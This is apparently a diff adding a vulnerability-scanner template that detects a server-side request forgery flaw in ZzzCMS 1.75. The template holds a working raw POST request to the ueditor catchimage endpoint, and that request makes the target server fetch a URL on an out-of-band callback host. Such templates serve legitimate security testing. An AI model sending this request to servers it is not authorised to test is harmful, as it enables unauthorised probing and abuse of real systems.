@@ -1,0 +1,37 @@
+id: zzzcms-ssrf
+info:
+  name: ZzzCMS 1.75 - Server-Side Request Forgery
+  severity: high
+  tags:
+  - zzzcms
+  - ssrf
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'POST /plugins/ueditor/php/controller.php?action=catchimage&upfolder=1 HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    source[0]=http://{{interactsh-url}}/{{filename}}.txt
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '{"state":'
+    - 'list":'
+  - type: status
+    status:
+    - 200
